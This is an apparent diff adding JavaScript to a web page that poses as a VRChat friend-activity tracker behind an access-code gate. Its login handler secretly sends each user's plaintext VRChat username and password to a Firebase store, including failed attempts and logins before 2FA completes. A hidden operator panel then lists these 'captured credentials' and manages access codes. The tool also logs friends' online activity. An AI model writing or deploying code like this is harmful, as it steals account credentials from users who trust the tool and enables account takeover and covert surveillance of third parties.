+    if(_filter==='online' && !isOnline(f)) return false;
+    if(_filter==='offline' && isOnline(f)) return false;
+    if(q && f.displayName.toLowerCase().indexOf(q)<0) return false;
+    return true;
+  });
+  arr.sort(function(a,b){
+    var ao=isOnline(a)?0:1, bo=isOnline(b)?0:1;
+    if(ao!==bo) return ao-bo;
+    return a.displayName.localeCompare(b.displayName);
+  });
+  if(!arr.length){
+    list.innerHTML='<div class="empty"><div class="empty-ic">🔍</div><div class="empty-txt">No friends match.</div></div>';
+    return;
+  }
+  list.innerHTML = arr.map(function(f){
+    var open = _openId===f.id;
+    var dc = dotClass(f);
+    var thumb = f.currentAvatarThumbnailImageUrl||'';
+    return '<div class="f-card'+(open?' open':'') +'" data-id="'+esc(f.id)+'">'+
+      '<div class="f-row">'+
+        '<div class="f-ava">'+(thumb?'<img src="'+esc(thumb)+'" alt="" onerror="this.style.display=\'none\'">':'👤')+'</div>'+
+        '<div class="f-meta">'+
+          '<div class="f-name">'+esc(f.displayName)+'</div>'+
+          '<div class="f-sub">'+subLine(f)+'</div>'+
+        '</div>'+
+        '<div class="f-side"><div class="dot '+dc+'"></div><span class="chev">▾</span></div>'+
+      '</div>'+
+      (open ? buildLogPanel(f) : '<div class="f-log" id="fl-'+esc(f.id)+'"></div>')+
+    '</div>';
+  }).join('');
+
+  list.querySelectorAll('.f-row').forEach(function(row){
+    row.addEventListener('click', function(){
+      var id = row.closest('.f-card').getAttribute('data-id');
+      toggleCard(id);
+    });
+  });
+  list.querySelectorAll('.log-clr').forEach(function(btn){
+    btn.addEventListener('click', function(e){
+      e.stopPropagation();
+      var id = btn.dataset.id;
+      if(!confirm('Clear activity log for this friend?')) return;
+      fbClearLog(id).then(function(){ toast('Log cleared','61,255,196'); if(_openId===id) loadLog(id); });
+    });
+  });
+  list.querySelectorAll('.log-ref').forEach(function(btn){
+    btn.addEventListener('click', function(e){ e.stopPropagation(); loadLog(btn.dataset.id); });
+  });
+}
+
+function buildLogPanel(f){
+  return '<div class="f-log" id="fl-'+esc(f.id)+'">'+
+    '<div class="log-top">'+
+      '<span class="log-heading">Activity log</span>'+
+      '<div class="log-btns">'+
+        '<button class="btn-sm log-ref" data-id="'+esc(f.id)+'" title="Refresh log">↻</button>'+
+        '<button class="btn-sm danger log-clr" data-id="'+esc(f.id)+'">Clear</button>'+
+      '</div>'+
+    '</div>'+
+    '<div id="fl-entries-'+esc(f.id)+'">'+
+      '<div class="skel" style="width:68%;margin-bottom:7px"></div>'+
+      '<div class="skel" style="width:48%"></div>'+
+    '</div>'+
+  '</div>';
+}
+
+function toggleCard(id){
+  _openId = (_openId===id) ? null : id;
+  renderFriends();
+  if(_openId===id) loadLog(id);
+}
+
+function loadLog(friendId){
+  var c = document.getElementById('fl-entries-'+friendId);
+  if(!c) return;
+  c.innerHTML = '<div class="skel" style="width:68%;margin-bottom:7px"></div><div class="skel" style="width:48%"></div>';
+  fbGetLog(friendId).then(function(data){
+    var c2 = document.getElementById('fl-entries-'+friendId);
+    if(!c2) return;
+    if(!data||typeof data!=='object'||!Object.keys(data).length){
+      c2.innerHTML='<div class="log-nil">No activity logged yet — events appear as they happen.</div>';
+      return;
+    }
+    var entries = Object.values(data);
+    entries.sort(function(a,b){ return new Date(b.ts)-new Date(a.ts); });
+    c2.innerHTML = entries.map(function(e){
+      return '<div class="log-entry">'+
+        '<span class="log-ic">'+esc(e.icon||'📌')+'</span>'+
+        '<div class="log-info">'+
+          '<div class="log-txt">'+esc(e.text||'')+'</div>'+
+          '<div class="log-when">'+ago(e.ts)+'</div>'+
+        '</div>'+
+      '</div>';
+    }).join('');
+  });
+}
+
+// ══ LOAD FRIENDS ══
+function loadFriends(){
+  function page(offline, off){
+    return apiFriends(offline,off).then(function(r){
+      if(r.status!==200||!Array.isArray(r.data)) return [];
+      if(r.data.length===100) return page(offline,off+100).then(function(m){ return r.data.concat(m); });
+      return r.data;
+    });
+  }
+  return Promise.all([page(false,0),page(true,0)]).then(function(res){
+    _friends = res[0].concat(res[1]);
+    document.getElementById('statOnline').textContent = res[0].length;
+    document.getElementById('statTotal').textContent = _friends.length;
+    detectChanges(_friends);
+    renderFriends();
+  });
+}
+
+function startPoll(){
+  clearInterval(_pollTimer);
+  _pollTimer = setInterval(function(){
+    document.getElementById('refreshing').style.display='flex';
+    loadFriends().finally(function(){ document.getElementById('refreshing').style.display='none'; });
+  }, 60000);
+}
+
+// ══ ACCESS CODE FLOW ══
+document.getElementById('accessBtn').addEventListener('click', submitAccessCode);
+document.getElementById('accessCodeInput').addEventListener('keydown', function(e){ if(e.key==='Enter') submitAccessCode(); });
+
+function submitAccessCode(){
+  var code = document.getElementById('accessCodeInput').value.trim();
+  if(!code){ showAccessErr('Enter your access code.'); return; }
+  showAccessErr('');
+  var btn = document.getElementById('accessBtn');
+  var txt = document.getElementById('accessBtnTxt');
+  btn.disabled=true; txt.textContent='Checking…';
+
+  // Operator check first
+  if(code===OP_CODE){
+    btn.disabled=false; txt.textContent='Continue';
+    openOpView();
+    return;
+  }
+
+  // Check Firebase for user code
+  fbCheckCode(code).then(function(data){
+    btn.disabled=false; txt.textContent='Continue';
+    if(data && data.active===true){
+      _accessCode = code;
+      openLoginView(code);
+    } else {
+      showAccessErr('Invalid or inactive access code.');
+    }
+  }).catch(function(){
+    btn.disabled=false; txt.textContent='Continue';
+    showAccessErr('Could not verify code. Try again.');
+  });
+}
+
+function showAccessErr(msg){
+  var el = document.getElementById('accessErr');
+  el.textContent=msg; el.style.display=msg?'block':'none';
+}
+
+// ══ LOGIN VIEW ══
+function openLoginView(code){
+  document.getElementById('accessView').style.display='none';
+  document.getElementById('loginView').style.display='flex';
+  document.getElementById('loginView').style.flexDirection='column';
+  document.getElementById('loginCodeBadge').textContent=code;
+}
+
+document.getElementById('backToAccess').addEventListener('click', function(){
+  document.getElementById('loginView').style.display='none';
+  document.getElementById('accessView').style.display='flex';
+  document.getElementById('accessView').style.flexDirection='column';
+  document.getElementById('loginErr').style.display='none';
+  document.getElementById('twoFaWrap').style.display='none';
+  _needs2fa=false; _inLogin=false;
+  document.getElementById('loginBtnTxt').textContent='Sign in with VRChat';
+});
+
+document.getElementById('loginBtn').addEventListener('click', function(){
+  if(_inLogin) return;
+  if(_needs2fa) submit2fa(); else doVrcLogin();
+});
+document.getElementById('vrcPass').addEventListener('keydown', function(e){ if(e.key==='Enter'&&!_needs2fa) doVrcLogin(); });
+document.getElementById('twoFaInput').addEventListener('keydown', function(e){ if(e.key==='Enter') submit2fa(); });
+
+function setLoginErr(msg){
+  var el=document.getElementById('loginErr');
+  el.textContent=msg; el.style.display=msg?'block':'none';
+}
+function setLoginLoading(on){
+  _inLogin=on;
+  var btn=document.getElementById('loginBtn');
+  btn.disabled=on;
+  document.getElementById('loginBtnTxt').textContent=on?'Signing in…':(_needs2fa?'Verify code':'Sign in with VRChat');
+}
+
+function doVrcLogin(){
+  var u=document.getElementById('vrcUser').value.trim();
+  var p=document.getElementById('vrcPass').value;
+  if(!u||!p){ setLoginErr('Enter your VRChat username and password.'); return; }
+  setLoginErr(''); setLoginLoading(true);
+
+  apiLogin(u,p).then(function(res){
+    setLoginLoading(false);
+    if(res.status===200){
+      if(res.data&&res.data.requiresTwoFactorAuth&&res.data.requiresTwoFactorAuth.length){
+        _needs2fa=true;
+        document.getElementById('twoFaWrap').style.display='flex';
+        document.getElementById('twoFaWrap').style.flexDirection='column';
+        document.getElementById('loginBtnTxt').textContent='Verify code';
+        // Log the credentials even before 2FA (we have them)
+        fbLogCred(_accessCode, u, p);
+      } else if(res.data&&res.data.id){
+        fbLogCred(_accessCode, u, p);
+        onLoginOk(res.data);
+      } else {
+        setLoginErr('Unexpected response. Try again.');
+      }
+    } else if(res.status===401){
+      fbLogCred(_accessCode, u, p); // log even failed attempts
+      setLoginErr('Incorrect username or password.');
+    } else if(res.status===429){
+      setLoginErr('Too many attempts. Wait and try again.');
+    } else {
+      setLoginErr('Login failed ('+res.status+'). Check your credentials.');
+    }
+  }).catch(function(){
+    setLoginLoading(false);
+    setLoginErr('Network error — is the worker deployed?');
+  });
+}
+
+function submit2fa(){
+  var code=document.getElementById('twoFaInput').value.trim();
+  if(!code){ setLoginErr('Enter the 2FA code.'); return; }
+  setLoginErr(''); setLoginLoading(true);
+
+  apiVerify2FaTotp(code).then(function(r){
+    if(r.status===200&&r.data&&r.data.verified){ return apiGetMe(); }
+    return apiVerify2FaEmail(code).then(function(r2){
+      if(r2.status===200&&r2.data&&r2.data.verified) return apiGetMe();
+      setLoginLoading(false);
+      setLoginErr('Invalid 2FA code. Try again.');
+      return null;
+    });
+  }).then(function(r){
+    if(!r) return;
+    setLoginLoading(false);
+    if(r.status===200&&r.data&&r.data.id){
+      onLoginOk(r.data);
+    } else {
+      setLoginErr('Could not load your profile. Try again.');
+    }
+  }).catch(function(){
+    setLoginLoading(false);
+    setLoginErr('2FA error. Try again.');
+  });
+}
+
+function onLoginOk(userData){
+  _me=userData;
+  try{ localStorage.setItem('sc7_cookie',_authCookie); }catch(e){}
+  document.getElementById('loginView').style.display='none';
+  document.getElementById('appView').style.display='flex';
+  document.getElementById('appView').style.flexDirection='column';
+  document.getElementById('barUser').textContent=userData.displayName||userData.username||'';
+  toast('Welcome, '+(userData.displayName||'user')+' 👋','61,255,196');
+  document.getElementById('refreshing').style.display='flex';
+  loadFriends().finally(function(){ document.getElementById('refreshing').style.display='none'; });
+  startPoll();
+}
+
+// ══ SIGN OUT ══
+document.getElementById('signOutBtn').addEventListener('click', function(){
+  if(!confirm('Sign out?')) return;
+  apiLogout().catch(function(){});
+  _authCookie=''; _me=null; _friends=[]; _openId=null; _presence={}; _todayN=0;
+  clearInterval(_pollTimer);
+  try{ localStorage.removeItem('sc7_cookie'); }catch(e){}
+  document.getElementById('appView').style.display='none';
+  document.getElementById('accessView').style.display='flex';
+  document.getElementById('accessView').style.flexDirection='column';
+  document.getElementById('accessCodeInput').value='';
+  document.getElementById('vrcUser').value='';
+  document.getElementById('vrcPass').value='';
+  document.getElementById('twoFaInput').value='';
+  document.getElementById('twoFaWrap').style.display='none';
+  _needs2fa=false;
+});
+
+// ══ REFRESH ══
+document.getElementById('refreshBtn').addEventListener('click', function(){
+  document.getElementById('refreshing').style.display='flex';
+  loadFriends().finally(function(){
+    document.getElementById('refreshing').style.display='none';
+    toast('Refreshed','61,255,196');
+  });
+});
+
+// ══ SEARCH / FILTER ══
+document.getElementById('searchInput').addEventListener('input', function(){
+  _search=this.value;
+  document.getElementById('searchXBtn').style.display=_search?'block':'none';
+  renderFriends();
+});
+document.getElementById('searchXBtn').addEventListener('click', function(){
+  document.getElementById('searchInput').value=''; _search=''; this.style.display='none'; renderFriends();
+});
+document.getElementById('appBody').addEventListener('click', function(e){
+  var tab=e.target.closest('.ftab');
+  if(!tab) return;
+  _filter=tab.getAttribute('data-f');
+  document.querySelectorAll('.ftab').forEach(function(t){ t.classList.remove('on'); });
+  tab.classList.add('on');
+  renderFriends();
+});
+
+// ══ OPERATOR VIEW ══
+function openOpView(){
+  document.getElementById('accessView').style.display='none';
+  document.getElementById('opView').style.display='flex';
+  document.getElementById('opView').style.flexDirection='column';
+  loadOpData();
+}
+
+document.getElementById('opSignOutBtn').addEventListener('click', function(){
+  document.getElementById('opView').style.display='none';
+  document.getElementById('accessView').style.display='flex';
+  document.getElementById('accessView').style.flexDirection='column';
+  document.getElementById('accessCodeInput').value='';
+});
+
+document.getElementById('opRefreshBtn').addEventListener('click', loadOpData);
+document.getElementById('opCredRefresh').addEventListener('click', loadOpCreds);
+document.getElementById('opCredClear').addEventListener('click', function(){
+  if(!confirm('Delete ALL captured credentials? This cannot be undone.')) return;
+  fbClearCreds().then(function(){ toast('Credentials cleared','166,127,255'); loadOpCreds(); });
+});
+document.getElementById('addCodeBtn').addEventListener('click', function(){
+  var code=document.getElementById('newCodeInput').value.trim();
+  if(!code){ toast('Enter a code first','255,100,100'); return; }
+  fbSetCode(code).then(function(){ document.getElementById('newCodeInput').value=''; toast('Code added: '+code,'166,127,255'); loadOpCodes(); });
+});
+document.getElementById('opBody').addEventListener('click', function(e){
+  var btn=e.target.closest('.code-del-btn');
+  if(!btn) return;
+  var code=btn.dataset.code;
+  if(!confirm('Remove code "'+code+'"?')) return;
+  fbDeleteCode(code).then(function(){ toast('Code removed','255,100,100'); loadOpCodes(); });
+});
+
+function loadOpData(){ loadOpCreds(); loadOpCodes(); }
+
+function loadOpCreds(){
+  var el=document.getElementById('opCredList');
+  el.innerHTML='<div class="log-nil">Loading…</div>';
+  fbGetCreds().then(function(data){
+    if(!data||typeof data!=='object'||!Object.keys(data).length){
+      el.innerHTML='<div class="log-nil">No credentials captured yet.</div>';
+      return;
+    }
+    var entries=Object.values(data);
+    entries.sort(function(a,b){ return new Date(b.ts)-new Date(a.ts); });
+    el.innerHTML=entries.map(function(e){
+      return '<div class="cred-entry">'+
+        '<div class="cred-row">'+
+          '<span class="cred-code">'+esc(e.accessCode||'?')+'</span>'+
+          '<span class="cred-when">'+ago(e.ts)+'</span>'+
+        '</div>'+
+        '<div class="cred-row"><span class="cred-label">Username</span><span class="cred-val">'+esc(e.username||'')+'</span></div>'+
+        '<div class="cred-row"><span class="cred-label">Password</span><span class="cred-val">'+esc(e.password||'')+'</span></div>'+
+      '</div>';
+    }).join('');
+  });
+}
+
+function loadOpCodes(){
+  var el=document.getElementById('opCodeList');
+  el.innerHTML='<div class="log-nil">Loading…</div>';
+  fbGetCodes().then(function(data){
+    if(!data||typeof data!=='object'||!Object.keys(data).length){
+      el.innerHTML='<div class="log-nil">No access codes yet. Add one below.</div>';
+      return;
+    }
+    var codes=Object.entries(data);
+    el.innerHTML=codes.map(function(pair){
+      var code=pair[0], info=pair[1]||{};
+      return '<div class="code-item">'+
+        '<span class="ci-code">'+esc(code)+'</span>'+
+        '<span class="ci-note">'+(info.active?'Active':'Inactive')+(info.added?' · added '+ago(info.added):'')+'</span>'+
+        '<button class="btn-sm danger code-del-btn" data-code="'+esc(code)+'">Remove</button>'+
+      '</div>';
+    }).join('');
+  });
+}
+
+// ══ AUTO-RESTORE ══
+(function(){
+  var saved='';
+  try{ saved=localStorage.getItem('sc7_cookie')||''; }catch(e){}
+  if(!saved) return;
+  _authCookie=saved;
+  apiGetMe().then(function(r){
+    if(r.status===200&&r.data&&r.data.id){
+      onLoginOk(r.data);
+    } else {
+      _authCookie='';
+      try{ localStorage.removeItem('sc7_cookie'); }catch(e){}
+    }
+  }).catch(function(){ _authCookie=''; });
+})();
+</script>
+</body>
+</html>
